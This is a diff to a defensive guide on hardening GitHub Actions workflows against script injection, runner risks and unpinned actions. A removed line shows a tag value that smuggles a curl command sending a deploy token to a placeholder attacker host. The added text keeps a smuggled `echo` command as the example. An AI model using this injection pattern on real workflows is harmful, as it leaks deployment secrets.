@@ -52,6 +52,9 @@ on:
         description: Release tag to deploy
         required: true
 
+permissions:
+  contents: read
+
 jobs:
   deploy:
     runs-on: ubuntu-latest
@@ -75,7 +78,7 @@ jobs:
           DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}
 ```
 
-Type `v1.4.0; curl -d "$DEPLOY_TOKEN" https://attacker.example` as the tag. The vulnerable step's script becomes two commands, and the second one sends the token away. In the fixed step the expression only sets the `TAG` variable. The shell reads `"$TAG"` as one quoted value and never parses it as code. The format check then rejects anything that is not a version, so even a harmless-looking odd value never reaches `deploy.sh`.
+Type `v1.4.0; echo injected` as the tag. The vulnerable step's script becomes two commands, and the second one runs. An attacker would put a command there that sends `$DEPLOY_TOKEN` to their own server. In the fixed step the expression only sets the `TAG` variable. The shell reads `"$TAG"` as one quoted value and never parses it as code. The format check then rejects anything that is not a version, so even a harmless-looking odd value never reaches `deploy.sh`.
 
 Apply the same rule to every value from the `github` context that an outsider can set. GitHub names titles, bodies, branch names, commit messages and email addresses as untrusted.
 
@@ -98,9 +101,9 @@ Keep the same <Term id="least-privilege">least privilege</Term> for stored secre
 
 ### Runner risks
 
-A [self-hosted runner](/delivery/github-actions/) sits inside your network and keeps its disk between jobs. A job that runs an attacker's code there can read files left by earlier jobs and reach internal systems. GitHub warns that self-hosted runners should almost never serve public repositories, where anyone can open a pull request.
+A [self-hosted runner](/delivery/github-actions/) sits inside your network and keeps its disk between jobs. A job that runs an attacker's code there can read files left by earlier jobs and reach internal systems. GitHub recommends self-hosted runners only for private repositories, because anyone can fork a public one and open a pull request.
 
-Third-party actions run on your runner too. A tag such as `@v4` can be moved to new code by whoever controls that repository. Pin actions you do not own to a full commit SHA, so the code cannot change under you.
+Third-party actions run on your runner too. A tag such as `@v4` can be moved to new code by whoever controls that repository. Pin actions you do not own to a full commit SHA, the 40-character hash that names one commit, so the code cannot change under you.
 
 ### Branch rules and reviews
 
@@ -145,7 +148,7 @@ grep -rnE '\$\{\{ *(inputs\.|github\.event\.|github\.head_ref)' .github/workflow
 .github/workflows/labels.yml:22:          echo "Title: ${{ github.event.pull_request.title }}"
 ```
 
-Both lines paste outside text into a shell. Move each value into `env:` and quote the variable.
+Both lines paste outside text into a shell. Move each value into `env:` and quote the variable. The search also lists safe `env:` lines, so read each hit.
 
 ## When it breaks
 
